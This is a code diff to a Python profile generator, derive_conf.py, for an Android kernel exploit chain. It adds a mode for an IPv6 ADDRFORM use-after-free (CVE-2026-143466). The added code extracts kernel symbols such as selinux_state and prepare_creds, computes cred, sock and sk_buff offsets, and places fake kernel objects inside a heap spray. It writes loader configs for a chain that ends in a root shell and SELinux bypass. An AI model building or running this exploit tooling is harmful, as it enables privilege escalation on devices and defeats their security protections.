@@ -39,6 +39,16 @@ profile's banner, page size, KMI and module pin:
   python3 derive_conf.py --image Image --tls-ko tls.ko \\
     --device "Redmi Note 15 Pro 4G" --output conf/cve-2026-145930/<banner>.conf
 
+UAR466 (CVE-2026-143466) derives its symbols and BTF offsets from the
+Image/vmlinux; the trace event ids and slab orders are read from the running
+device:
+
+  python3 derive_conf.py --image Image --uar466 \
+    --uar-event-kmem-cache-alloc 257 --uar-event-mm-page-alloc 263 \
+    --uar-event-inet-sock-set-state 984 \
+    --device "Google Pixel 7a (lynx)" \
+    --output conf/cve-2026-143466/<banner>.conf
+
 It refuses the pair when the module's `vermagic` release does not match the
 Image's. That is stricter than the kernel, which only enforces the KMI: with
 `CONFIG_MODVERSIONS` on, `same_magic()` skips the release token, so a module
@@ -87,11 +97,45 @@ EXPLOIT = 'cve-2026-98260'
 # and the tls.ko that Image accepts.
 EXPLOIT_DIRTYWRAP = 'cve-2026-145930'
 
+# The IPv6 ADDRFORM UAR exploit (UAR466).  Its profile carries per-build
+# addresses and offsets derived from the Image/vmlinux/BTF, plus a few facts
+# read from the running device's tracefs and slabinfo.
+EXPLOIT_UAR466 = 'cve-2026-143466'
+
 # Keys the DirtyWrap loader (p7a/dirtywrap/src/dw_entry.c) needs. `release` is
 # what the binary compares to uname -r; tls_module is the only other gate it
 # checks at load time, and the app additionally requires tls_vermagic.
 DIRTYWRAP_REQUIRED = ('exploit', 'release', 'ksu_kmi', 'tls_module',
                       'tls_vermagic', 'page_size')
+
+# Keys the UAR466 loader (p7a/uar466/uar466_entry.c) requires non-zero.
+UAR466_REQUIRED = (
+    'exploit', 'release', 'ksu_kmi', 'page_size',
+    'sock_rfree_jt', 'sock_wfree_jt', 'selinux_state', 'prepare_creds',
+    'tcp_memory_per_cpu_fw_alloc', 'prepare_creds_callsite_off',
+    'kaslr_align', 'kaslr_max_slide', 'direct_map_base', 'page_offset',
+    'base_mask', 'memstart_align',
+    'event_inet_sock_set_state', 'event_kmem_cache_alloc',
+    'event_mm_page_alloc', 'uds_order', 'uds_gfp', 'uds_header_len',
+    'tcpv6_req_bytes', 'cred_req_bytes', 'tcpv6_object_bytes',
+    'tcpv6_objects_per_slab', 'off_tcp6_pinfo',
+    'off_cred_uid', 'off_cred_gid', 'off_cred_euid', 'off_cred_egid',
+    'off_cred_fsuid', 'off_cred_fsgid', 'off_cred_cap_prm',
+    'off_cred_cap_eff', 'off_cred_cap_bset', 'off_cred_cap_inh',
+    'off_cred_securebits',
+    'off_sock_rmem_alloc', 'off_sock_sk_prot', 'off_sock_sk_forward_alloc',
+    'off_sock_sk_wmem_alloc', 'off_proto_memory_allocated',
+    'off_proto_per_cpu_fw_alloc', 'off_skb_sk', 'off_skb_destructor',
+    'off_skb_truesize', 'off_skb_users', 'off_skb_head', 'off_skb_end',
+    'off_skb_cloned', 'off_skb_active_extensions', 'off_skb_fclone_ref',
+    'off_skb_shinfo_dataref', 'off_ipv6_pinfo_acl', 'off_ipv6_pinfo_opt',
+    'off_ipv6_pinfo_pktoptions', 'off_ipv6_pinfo_rxpmtu',
+    'off_fake_skb', 'off_fake_shinfo', 'off_fake_sock', 'off_fake_proto',
+    'off_fake_dummy', 'churn_rounds', 'churn_sockets',
+)
+
+# The fixed UDS spray length in p7a/uar466/src/uar_143466_lpe.c.
+UAR466_UDS_LEN = 48768
 
 # Keep this in sync with SAMSUNG_MANAGER_PACKAGE in p7a/timer_p7a.c.
 SAMSUNG_MANAGER_PACKAGE = 'me.weishu.kernelsu'
@@ -1473,6 +1517,450 @@ def default_dirtywrap_output(conf):
     return f"conf/{EXPLOIT_DIRTYWRAP}/{conf['release']}.conf"
 
 
+def image_config(image_path):
+    """Return the embedded IKCONFIG as a dict, or None when absent."""
+    data = image_bytes(image_path)
+    start = data.find(b'IKCFG_ST')
+    if start < 0:
+        return None
+    blob = data[start + 8:]
+    end = blob.find(b'IKCFG_ED')
+    if end < 0:
+        return None
+    try:
+        text = gzip.decompress(blob[:end]).decode('utf-8', 'replace')
+    except OSError:
+        return None
+    out = {}
+    for line in text.splitlines():
+        if '=' in line:
+            k, v = line.split('=', 1)
+            out[k] = v
+        elif line.startswith('# CONFIG_') and line.endswith(' is not set'):
+            out[line[2:-len(' is not set')].strip()] = 'n'
+    return out
+
+def parse_btf_types(btf_path):
+    """Raw bpftool BTF types by id: kind, name, size, members, target."""
+    raw = run(['bpftool', 'btf', 'dump', 'file', str(btf_path),
+               'format', 'raw'])
+    types = {}
+    cur = None
+    for line in raw.splitlines():
+        m = re.match(r"\[(\d+)\] (\w+) '([^']*)'(.*)", line)
+        if m:
+            tid = int(m.group(1))
+            kind = m.group(2)
+            name = m.group(3)
+            rest = m.group(4)
+            size_m = re.search(r'size=(\d+)', rest)
+            target_m = re.search(r'type_id=(\d+)', rest)
+            types[tid] = {
+                'kind': kind,
+                'name': name,
+                'size': int(size_m.group(1)) if size_m else None,
+                'members': [],
+                'target': int(target_m.group(1)) if target_m else None,
+            }
+            cur = tid if kind in ('STRUCT', 'UNION') else None
+            continue
+        if cur is not None:
+            mm = re.match(
+                r"\s+'([^']*)' type_id=(\d+)(?: bits_offset=(\d+))?", line)
+            if mm:
+                types[cur]['members'].append(
+                    (mm.group(1), int(mm.group(2)),
+                     int(mm.group(3) or 0)))
+            elif re.match(r'^\[', line):
+                cur = None
+    return types
+
+def btf_unwrap(types, tid):
+    seen = set()
+    while tid in types and tid not in seen:
+        seen.add(tid)
+        t = types[tid]
+        if t['kind'] in ('TYPEDEF', 'CONST', 'VOLATILE', 'RESTRICT') \
+                and t['target']:
+            tid = t['target']
+            continue
+        break
+    return tid
+
+def btf_struct_id(types, name):
+    ids = [i for i, t in types.items()
+           if t['kind'] == 'STRUCT' and t['name'] == name]
+    if not ids:
+        raise DeriveError(f"BTF has no struct '{name}'")
+    return max(ids, key=lambda i: types[i]['size'] or 0)
+
+def btf_size(types, name):
+    return types[btf_struct_id(types, name)]['size']
+
+def _btf_find_member(types, tid, target, base, anon_only):
+    tid = btf_unwrap(types, tid)
+    t = types.get(tid)
+    if not t or t['kind'] not in ('STRUCT', 'UNION'):
+        return None
+    found = []
+    for mname, mtid, bits in t['members']:
+        off = base + bits // 8
+        if mname == target:
+            found.append(off)
+        elif anon_only and mname == '(anon)':
+            r = _btf_find_member(types, mtid, target, off, True)
+            if r is not None:
+                found.append(r)
+    if not found:
+        return None
+    return found[0]
+
+def btf_offset(types, root, elem, path=None):
+    """Byte offset of elem in root, or path fields in root."""
+    tid = btf_struct_id(types, root)
+    if path:
+        off = 0
+        for seg in path:
+            tid = btf_unwrap(types, tid)
+            t = types.get(tid)
+            if not t or t['kind'] not in ('STRUCT', 'UNION'):
+                raise DeriveError(
+                    f"BTF path {root}.{'.'.join(path)} leaves a struct")
+            hit = None
+            for mname, mtid, bits in t['members']:
+                if mname == seg:
+                    hit = (mtid, bits // 8)
+                    break
+            if hit is None:
+                raise DeriveError(
+                    f"BTF {root} has no field '{seg}'")
+            tid = hit[0]
+            off += hit[1]
+        return off
+    off = _btf_find_member(types, tid, elem, 0, True)
+    if off is None:
+        raise DeriveError(f"BTF {root} has no field '{elem}'")
+    return off
+
+def find_prepare_creds_callsite(vmlinux, symbols):
+    """Offset of the instruction after the kmem_cache_alloc call."""
+    fn = symbols.get('prepare_creds')
+    if not fn:
+        raise DeriveError("symbol not in kallsyms: prepare_creds")
+    alloc = symbols.get('kmem_cache_alloc') or \
+        symbols.get('kmem_cache_alloc_noprof')
+    if not alloc:
+        raise DeriveError("symbol not in kallsyms: kmem_cache_alloc")
+    for addr, mnem, ops in disassemble_at(vmlinux, fn, 0x400):
+        if mnem != 'bl':
+            continue
+        m = re.search(r'0x[0-9a-fA-F]+', ops)
+        if m and int(m.group(0), 16) == alloc:
+            # Tracepoint call_site is the return address (the instruction
+            # after the call), not the call instruction itself.
+            off = addr - fn + 4
+            if off <= 4 or off > 0x3ff:
+                break
+            return off
+    raise DeriveError("prepare_creds has no kmem_cache_alloc call")
+
+def derive_uar466(args):
+    """Derive a UAR466 profile from the Image, vmlinux/BTF and device facts."""
+    print(f"\n=== Deriving UAR466 conf for "
+          f"{args.device or args.device_model or 'unknown device'} ===\n")
+    if not (args.device or args.device_model):
+        raise DeriveError("pass --device: the app's profile list needs a "
+                          "'# Device:' label")
+
+    source = args.image or args.vmlinux
+    banner = get_banner(source)
+    release = args.release or banner
+    if args.release and args.release != banner:
+        print(f"[!] --release '{args.release}' differs from the Image banner "
+              f"'{banner}'; using the banner", file=sys.stderr)
+        release = banner
+    page_size = args.page_size or get_page_size(source)
+    if page_size != 4096:
+        raise DeriveError("--uar466 currently derives 4K profiles only; "
+                          f"{source} reports page_size={page_size}")
+    print(f"[+] release={release}  page_size={page_size}")
+
+    cfg = image_config(source)
+    if cfg is None:
+        raise DeriveError(f"{source} has no embedded IKCONFIG; cannot read "
+                          "CONFIG_ARM64_VA_BITS")
+    va_bits = cfg.get('CONFIG_ARM64_VA_BITS')
+    if not va_bits:
+        for bits in ('39', '48', '52'):
+            if cfg.get(f'CONFIG_ARM64_VA_BITS_{bits}') == 'y':
+                va_bits = bits
+                break
+    if not va_bits:
+        raise DeriveError("CONFIG_ARM64_VA_BITS is not in the Image config")
+    va_bits = int(va_bits)
+    if va_bits != 39:
+        raise DeriveError(f"VA_BITS={va_bits}: --uar466 has only the 39-bit "
+                          "VA layout used by the validated profiles")
+    page_offset = (-(1 << va_bits)) & ((1 << 64) - 1)
+    print(f"[+] VA_BITS={va_bits}  page_offset={page_offset:#x}")
+
+    for name in ('uar_event_kmem_cache_alloc', 'uar_event_mm_page_alloc',
+                 'uar_event_inet_sock_set_state'):
+        value = getattr(args, name)
+        if not value:
+            flag = '--uar-' + name[len('uar_'):].replace('_', '-')
+            raise DeriveError(
+                f"{flag} is required: read the trace event id on the device "
+                "from /sys/kernel/tracing/events/<group>/<name>/id")
+
+    vmlinux = args.vmlinux
+    sections = elf_sections(vmlinux)
+    symbols = get_symbols(vmlinux)
+    sizes = get_symbol_sizes(vmlinux)
+    print(f"[+] {len(symbols)} symbols, {len(sections)} sections")
+
+    def sym(name):
+        val = symbols.get(name)
+        if not val:
+            raise DeriveError(f"symbol not in kallsyms: {name}")
+        return val
+
+    callsite_off = find_prepare_creds_callsite(vmlinux, symbols)
+    print(f"[+] prepare_creds kmem_cache_alloc call at +{callsite_off:#x}")
+
+    btf_path = find_btf(vmlinux, source, args.workdir)
+    types = parse_btf_types(btf_path)
+    print(f"[+] {len(types)} BTF types")
+
+    cred_btf_size = btf_size(types, 'cred')
+    cred_req = find_cred_req(vmlinux, symbols, sizes, cred_btf_size)
+    tcp6_size = btf_size(types, 'tcp6_sock')
+    tcpv6_object = (tcp6_size + 63) & ~63
+    tcp_order = args.uar_tcpv6_slab_order
+    if tcp_order < 0 or tcp_order > 10:
+        raise DeriveError(f"implausible tcpv6 slab order {tcp_order}")
+    tcpv6_objects = (page_size << tcp_order) // tcpv6_object
+    if tcpv6_objects < 1:
+        raise DeriveError("tcpv6 object does not fit in one slab")
+    uds_order = args.uar_uds_order
+    if uds_order < 0 or uds_order > 10:
+        raise DeriveError(f"implausible uds order {uds_order}")
+    frag = page_size << uds_order
+    uds_header = UAR466_UDS_LEN - frag
+    if uds_header <= 0:
+        raise DeriveError(
+            f"uds order {uds_order} frag {frag} does not fit in "
+            f"{UAR466_UDS_LEN}-byte dgram")
+
+    off_tcp6_pinfo = btf_offset(types, 'tcp6_sock', None, ['inet6'])
+    off_pktoptions = btf_offset(types, 'ipv6_pinfo', 'pktoptions')
+    guard = off_tcp6_pinfo + off_pktoptions
+    fake_skb = guard + 8
+    fake_shinfo = fake_skb + btf_size(types, 'sk_buff_fclones')
+    fake_sock = fake_shinfo + btf_size(types, 'skb_shared_info')
+    fake_proto = fake_sock + btf_size(types, 'sock')
+    fake_dummy = fake_proto + btf_size(types, 'proto')
+    next_guard = tcpv6_object + guard
+    if fake_dummy + 8 > next_guard:
+        raise DeriveError(
+            f"fake objects end at {fake_dummy + 8:#x}, past the next "
+            f"pktoptions guard at {next_guard:#x}")
+
+    off_cred_uid = btf_offset(types, 'cred', 'uid')
+    off_cred_gid = btf_offset(types, 'cred', 'gid')
+    off_cred_euid = btf_offset(types, 'cred', 'euid')
+    off_cred_egid = btf_offset(types, 'cred', 'egid')
+    off_cred_fsuid = btf_offset(types, 'cred', 'fsuid')
+    off_cred_fsgid = btf_offset(types, 'cred', 'fsgid')
+    off_cred_cap_inh = btf_offset(types, 'cred', 'cap_inheritable')
+    off_cred_cap_prm = btf_offset(types, 'cred', 'cap_permitted')
+    off_cred_cap_eff = btf_offset(types, 'cred', 'cap_effective')
+    off_cred_cap_bset = btf_offset(types, 'cred', 'cap_bset')
+    off_cred_securebits = btf_offset(types, 'cred', 'securebits')
+
+    conf = {
+        'exploit': EXPLOIT_UAR466,
+        'release': release,
+        'schema_version': 1,
+        'ksu_kmi': ksu_kmi_for(release),
+        'page_size': page_size,
+
+        'sock_rfree_jt': sym('sock_rfree'),
+        'sock_wfree_jt': sym('__sock_wfree'),
+        'selinux_state': sym('selinux_state'),
+        'prepare_creds': sym('prepare_creds'),
+        'tcp_memory_per_cpu_fw_alloc': sym('tcp_memory_per_cpu_fw_alloc'),
+        'init_task': sym('init_task'),
+        'prepare_creds_callsite_off': callsite_off,
+
+        'kaslr_align': 0x200000,
+        'kaslr_max_slide': 0x3e00000000,
+        'direct_map_base': page_offset,
+        'page_offset': page_offset,
+        'base_mask': (page_size << tcp_order) - 1,
+        'memstart_align': 1 << 30,
+
+        'event_kmem_cache_alloc': args.uar_event_kmem_cache_alloc,
+        'event_mm_page_alloc': args.uar_event_mm_page_alloc,
+        'event_inet_sock_set_state': args.uar_event_inet_sock_set_state,
+        'uds_order': uds_order,
+        'uds_gfp': args.uar_uds_gfp,
+        'uds_header_len': uds_header,
+        'tcpv6_req_bytes': tcp6_size,
+        'tcpv6_object_bytes': tcpv6_object,
+        'tcpv6_objects_per_slab': tcpv6_objects,
+        'cred_req_bytes': cred_req,
+
+        'off_task_tasks': btf_offset(types, 'task_struct', 'tasks'),
+        'off_task_cred': btf_offset(types, 'task_struct', 'cred'),
+        'off_cred_uid': off_cred_uid,
+        'off_cred_gid': off_cred_gid,
+        'off_cred_euid': off_cred_euid,
+        'off_cred_egid': off_cred_egid,
+        'off_cred_fsuid': off_cred_fsuid,
+        'off_cred_fsgid': off_cred_fsgid,
+        'off_cred_cap_prm': off_cred_cap_prm,
+        'off_cred_cap_eff': off_cred_cap_eff,
+        'off_cred_cap_bset': off_cred_cap_bset,
+        'off_cred_cap_inh': off_cred_cap_inh,
+        'off_cred_securebits': off_cred_securebits,
+
+        'off_sock_rmem_alloc': btf_offset(
+            types, 'sock', None, ['sk_backlog', 'rmem_alloc']),
+        'off_sock_sk_prot': btf_offset(
+            types, 'sock', None, ['__sk_common', 'skc_prot']),
+        'off_sock_sk_forward_alloc': btf_offset(
+            types, 'sock', 'sk_forward_alloc'),
+        'off_sock_sk_wmem_alloc': btf_offset(
+            types, 'sock', 'sk_wmem_alloc'),
+        'off_proto_memory_allocated': btf_offset(
+            types, 'proto', 'memory_allocated'),
+        'off_proto_per_cpu_fw_alloc': btf_offset(
+            types, 'proto', 'per_cpu_fw_alloc'),
+        'off_skb_sk': btf_offset(types, 'sk_buff', 'sk'),
+        'off_skb_destructor': btf_offset(types, 'sk_buff', 'destructor'),
+        'off_skb_truesize': btf_offset(types, 'sk_buff', 'truesize'),
+        'off_skb_users': btf_offset(types, 'sk_buff', 'users'),
+        'off_skb_head': btf_offset(types, 'sk_buff', 'head'),
+        'off_skb_end': btf_offset(types, 'sk_buff', 'end'),
+        'off_skb_cloned': btf_offset(types, 'sk_buff', 'cloned'),
+        'off_skb_active_extensions': btf_offset(
+            types, 'sk_buff', 'active_extensions'),
+        'off_skb_fclone_ref': btf_offset(
+            types, 'sk_buff_fclones', 'fclone_ref'),
+        'off_skb_shinfo_dataref': btf_offset(
+            types, 'skb_shared_info', 'dataref'),
+        'off_ipv6_pinfo_acl': btf_offset(
+            types, 'ipv6_pinfo', 'ipv6_ac_list'),
+        'off_ipv6_pinfo_opt': btf_offset(types, 'ipv6_pinfo', 'opt'),
+        'off_ipv6_pinfo_pktoptions': off_pktoptions,
+        'off_ipv6_pinfo_rxpmtu': btf_offset(
+            types, 'ipv6_pinfo', 'rxpmtu'),
+        'off_tcp6_pinfo': off_tcp6_pinfo,
+        'off_fake_skb': fake_skb,
+        'off_fake_shinfo': fake_shinfo,
+        'off_fake_sock': fake_sock,
+        'off_fake_proto': fake_proto,
+        'off_fake_dummy': fake_dummy,
+        'churn_rounds': 2,
+        'churn_sockets': 512,
+        'release_delay_ms': 1000,
+    }
+    return conf
+
+def validate_uar466(conf):
+    """The invariants the app and the UAR466 loader assert at load time."""
+    problems = []
+    for key in UAR466_REQUIRED:
+        value = conf.get(key)
+        if value is None or value == '' or value == 0:
+            problems.append(f"missing or zero {key}")
+    page_size = conf.get('page_size') or 0
+    if page_size <= 0 or (page_size & (page_size - 1)) != 0:
+        problems.append("page_size is not a power of two")
+    if conf.get('exploit') != EXPLOIT_UAR466:
+        problems.append(f"exploit is not {EXPLOIT_UAR466}")
+    return problems
+
+def write_uar466_conf(conf, output_path, device_name):
+    def text(value, label):
+        value = str(value)
+        if any(ch in value for ch in ('"', '\\', '\n', '\r')):
+            raise DeriveError(f"{label} contains a quote, backslash or newline")
+        return value
+
+    def hx(key):
+        return f'{key} = 0x{int(conf[key]):x}'
+
+    def dec(key):
+        return f'{key} = {int(conf[key])}'
+
+    lines = []
+    if device_name:
+        lines.append(f'# Device: {text(device_name, "device name")}')
+    lines.append('# UAR466 (CVE-2026-143466) kernel profile')
+    lines.append('# Generated by scripts/derive_conf.py --uar466')
+    lines.append('# IPV6_ADDRFORM stale ipv6_pinfo -> sock_rfree/sock_wfree writes')
+    lines.append(f'exploit = "{EXPLOIT_UAR466}"')
+    lines.append(f'release = "{text(conf["release"], "release")}"')
+    lines.append(f'schema_version = {int(conf["schema_version"])}')
+    lines.append(f'ksu_kmi = "{text(conf["ksu_kmi"], "KMI")}"')
+    lines.append(dec('page_size'))
+    lines.append('')
+    lines.append('# symbols (link-time; the engine adds the leaked slide)')
+    for key in ('sock_rfree_jt', 'sock_wfree_jt', 'selinux_state',
+                'prepare_creds', 'tcp_memory_per_cpu_fw_alloc', 'init_task'):
+        lines.append(hx(key))
+    lines.append(hx('prepare_creds_callsite_off'))
+    lines.append('')
+    lines.append('# vm layout')
+    for key in ('kaslr_align', 'kaslr_max_slide', 'direct_map_base',
+                'page_offset', 'base_mask', 'memstart_align'):
+        lines.append(hx(key))
+    lines.append('')
+    lines.append('# trace event ids and measured object geometry')
+    for key in ('event_kmem_cache_alloc', 'event_mm_page_alloc',
+                'event_inet_sock_set_state', 'uds_order', 'uds_gfp',
+                'uds_header_len', 'tcpv6_req_bytes', 'tcpv6_object_bytes',
+                'tcpv6_objects_per_slab', 'cred_req_bytes'):
+        lines.append(hx(key))
+    lines.append('')
+    lines.append('# cred / task offsets')
+    for key in ('off_task_tasks', 'off_task_cred',
+                'off_cred_uid', 'off_cred_gid', 'off_cred_euid',
+                'off_cred_egid', 'off_cred_fsuid', 'off_cred_fsgid',
+                'off_cred_cap_prm', 'off_cred_cap_eff', 'off_cred_cap_bset',
+                'off_cred_cap_inh', 'off_cred_securebits'):
+        lines.append(hx(key))
+    lines.append('')
+    lines.append('# sock / proto / skb / ipv6_pinfo offsets')
+    for key in ('off_sock_rmem_alloc', 'off_sock_sk_prot',
+                'off_sock_sk_forward_alloc', 'off_sock_sk_wmem_alloc',
+                'off_proto_memory_allocated', 'off_proto_per_cpu_fw_alloc',
+                'off_skb_sk', 'off_skb_destructor', 'off_skb_truesize',
+                'off_skb_users', 'off_skb_head', 'off_skb_end',
+                'off_skb_cloned', 'off_skb_active_extensions',
+                'off_skb_fclone_ref', 'off_skb_shinfo_dataref',
+                'off_ipv6_pinfo_acl', 'off_ipv6_pinfo_opt',
+                'off_ipv6_pinfo_pktoptions', 'off_ipv6_pinfo_rxpmtu',
+                'off_tcp6_pinfo'):
+        lines.append(hx(key))
+    lines.append('')
+    lines.append('# fake objects inside the order-3 UDS frag')
+    for key in ('off_fake_skb', 'off_fake_shinfo', 'off_fake_sock',
+                'off_fake_proto', 'off_fake_dummy'):
+        lines.append(hx(key))
+    lines.append('')
+    lines.append('# slab release tuning')
+    for key in ('release_delay_ms', 'churn_rounds', 'churn_sockets'):
+        lines.append(dec(key))
+    Path(output_path).parent.mkdir(parents=True, exist_ok=True)
+    Path(output_path).write_text('\n'.join(lines) + '\n')
+    print(f"\n[+] wrote {output_path}")
+
+def default_uar466_output(conf):
+    return f"conf/{EXPLOIT_UAR466}/{conf['release']}.conf"
+
 def va_window(page_size):
     """
     The direct-map window the exploit's calibrate_base() vote must land in.
@@ -2026,6 +2514,21 @@ def main():
                          'switches the script to DirtyWrap '
                          '(cve-2026-145930) and derives that profile instead '
                          'of the timer one')
+    ap.add_argument('--uar466', action='store_true',
+                    help='derive a UAR466 (cve-2026-143466) profile from the '
+                         'Image, vmlinux/BTF and the device trace event ids')
+    ap.add_argument('--uar-event-kmem-cache-alloc', default=None, type=int,
+                    help='trace event id of kmem:kmem_cache_alloc')
+    ap.add_argument('--uar-event-mm-page-alloc', default=None, type=int,
+                    help='trace event id of kmem:mm_page_alloc')
+    ap.add_argument('--uar-event-inet-sock-set-state', default=None, type=int,
+                    help='trace event id of sock:inet_sock_set_state')
+    ap.add_argument('--uar-uds-order', default=3, type=int,
+                    help='UDS frag slab order (default 3)')
+    ap.add_argument('--uar-uds-gfp', default=0x5428c0, type=lambda v: int(v, 0),
+                    help='UDS frag gfp flags from the device trace record')
+    ap.add_argument('--uar-tcpv6-slab-order', default=3, type=int,
+                    help='TCPv6 slab order from /proc/slabinfo (default 3)')
     ap.add_argument('--output', default=None,
                     help='output .conf path (default: '
                          'conf/cve-2026-98260/<banner>.conf, or '
@@ -2051,7 +2554,13 @@ def main():
         if not Path(args.tls_ko).is_file():
             ap.error(f'--tls-ko {args.tls_ko} is not a file')
 
+    if args.uar466:
+        if args.samsung or args.inspect_samsung or args.tls_ko:
+            ap.error('--uar466 cannot be combined with --samsung, '
+                     '--inspect-samsung or --tls-ko')
+
     dirtywrap = bool(args.tls_ko)
+    uar466 = bool(args.uar466)
 
     temporary = None
     try:
@@ -2062,7 +2571,8 @@ def main():
         prepare_inputs(args)
         if args.inspect_samsung:
             return inspect_samsung(args)
-        conf = derive_dirtywrap(args) if dirtywrap else derive(args)
+        conf = (derive_dirtywrap(args) if dirtywrap
+                else derive_uar466(args) if uar466 else derive(args))
     except DeriveError as exc:
         print(f"\n[error] {exc}", file=sys.stderr)
         print("[error] refusing to write a conf from incomplete constants",
@@ -2072,7 +2582,8 @@ def main():
         if temporary is not None:
             temporary.cleanup()
 
-    problems = validate_dirtywrap(conf) if dirtywrap else validate(conf)
+    problems = (validate_dirtywrap(conf) if dirtywrap
+                else validate_uar466(conf) if uar466 else validate(conf))
     if problems:
         print("\n[error] F6 selfcheck would fail:", file=sys.stderr)
         for problem in problems:
@@ -2080,9 +2591,12 @@ def main():
         return 1
 
     try:
-        output = args.output or (default_dirtywrap_output(conf) if dirtywrap
-                                 else default_output(args, conf))
+        output = args.output or (
+            default_dirtywrap_output(conf) if dirtywrap
+            else default_uar466_output(conf) if uar466
+            else default_output(args, conf))
         (write_dirtywrap_conf if dirtywrap
+         else write_uar466_conf if uar466
          else write_conf)(conf, output, args.device)
     except (DeriveError, OSError) as exc:
         print(f"\n[error] {exc}", file=sys.stderr)
@@ -2106,6 +2620,18 @@ def main():
               "changed=960'); 'restore' must verify")
         print("  full stage 1 (netd re-exec, root shell, SELinux, KernelSU) "
               "is device-only")
+        return 0
+
+    if uar466:
+        missing = [key for key in UAR466_REQUIRED if key not in written]
+        if missing:
+            print(f"[error] conf is missing loader-required keys: {missing}",
+                  file=sys.stderr)
+            return 1
+        print(f"\nDone. This file is a candidate, not a port. Before it ships:")
+        print(f"  F6  timer --exploit {EXPLOIT_UAR466} --conf {output} selfcheck")
+        print(f"  F6  timer --exploit {EXPLOIT_UAR466} --conf {output} target")
+        print("  then run the chain on the device with the binary as UID 2000")
         return 0
 
     missing = [key for key in REQUIRED_BY_LOADER if key not in written]
